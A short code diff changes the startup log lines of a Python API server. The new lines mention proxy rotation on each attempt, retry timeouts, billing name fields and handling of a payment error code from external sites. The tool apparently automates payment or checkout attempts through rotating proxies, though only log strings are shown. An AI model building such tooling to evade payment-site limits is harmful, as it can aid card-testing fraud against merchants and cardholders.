-    print(f"[API] Permalink retry           -> YES (rotates proxy per attempt)")
+    print(f"[API] Version: 3.9.0")
+    print(f"[API] Supports &proxies= proxy rotation")
+    print(f"[API] Fast timeouts 30s × 2 retries = 60s max")
+    print(f"[API] Billing address includes firstName/lastName")
+    print(f"[API] SITE_ERROR_CODES handles PAYMENTS_FIRST_NAME_REQUIRED")
     uvicorn.run(app, host="0.0.0.0", port=PORT, log_level="info")
